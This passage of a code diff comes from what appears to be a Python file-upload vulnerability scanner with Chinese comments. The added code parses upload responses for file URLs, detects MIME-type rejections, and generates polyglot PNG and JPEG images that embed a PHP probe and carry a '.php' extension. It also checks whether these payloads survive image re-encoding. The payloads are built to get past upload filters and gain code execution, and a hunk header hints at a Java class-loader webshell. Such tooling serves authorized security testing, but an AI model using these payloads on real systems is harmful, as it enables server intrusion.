+            if not value and isinstance(data.get("data"), dict):
+                value = data["data"].get(field)
+            if not value and isinstance(data.get("data"), list) and data["data"]:
+                value = data["data"][0].get(field) if isinstance(data["data"][0], dict) else None
+        elif isinstance(data, list) and data and isinstance(data[0], dict):
+            value = data[0].get(field)
+        if isinstance(value, str) and value.strip():
+            from urllib.parse import urljoin as _uj
+            return _uj(base_url, value.strip())
+        return None
+
+    def _profile_exempt_signal(self, response: Any) -> Optional[str]:
+        """【M7】检测响应中的画像豁免信号（mime_rejected / image_reencoded）。"""
+        if not self._app_profile:
+            return None
+        try:
+            text = (response.text or "")
+        except Exception:
+            text = ""
+        status = getattr(response, "status_code", 0)
+        low = text.lower()
+        if status in (400, 415, 422, 403) and any(
+                k in low for k in ("failed upload verification", "file type not allowed",
+                                   "unsupported", "validationerror", "mimetype",
+                                   "不允许", "类型不允许")):
+            return "mime_rejected"
+        return None
 
     @staticmethod
     def _payload_key(payload: dict) -> tuple:
@@ -1653,6 +2588,20 @@ class U extends ClassLoader{{U(ClassLoader c){{super(c);}}
                 (random.randint(150, 255), random.randint(150, 255), random.randint(150, 255)),
             ).save(_buf2, 'JPEG', quality=85)
             _struct_jpg = _pb.create_jpeg_com_php(_buf2.getvalue(), _probe_php)
+            # 【M6】GD 模拟抗性自检：test_gd_resistance 接入生成回路，
+            # 结果记录到 self._m6_selfcheck，由 scan() 显式输出（失败可见）。
+            # 注意：GD 实测（v1.4.0 M6 实验）为全量重编码，自检通过仅说明
+            # "在保留元数据的管线（PIL/部分 ImageMagick）下存活"，
+            # 不代表可通过 PHP GD 二次渲染。
+            _m6_selfcheck = getattr(self, "_m6_selfcheck", [])
+            for _chk_name, _chk_data in (("polyglot_png_struct", _struct_png),
+                                         ("polyglot_jpg_struct", _struct_jpg)):
+                try:
+                    _chk_ok, _chk_msg = _pb.test_gd_resistance(_chk_data)
+                except Exception as _chk_exc:
+                    _chk_ok, _chk_msg = False, f"自检异常: {_chk_exc}"
+                _m6_selfcheck.append({"payload": _chk_name, "passed": _chk_ok, "detail": _chk_msg})
+            self._m6_selfcheck = _m6_selfcheck
             payloads.append({
                 "type": "polyglot_jpg_struct",
                 "ext": "php",
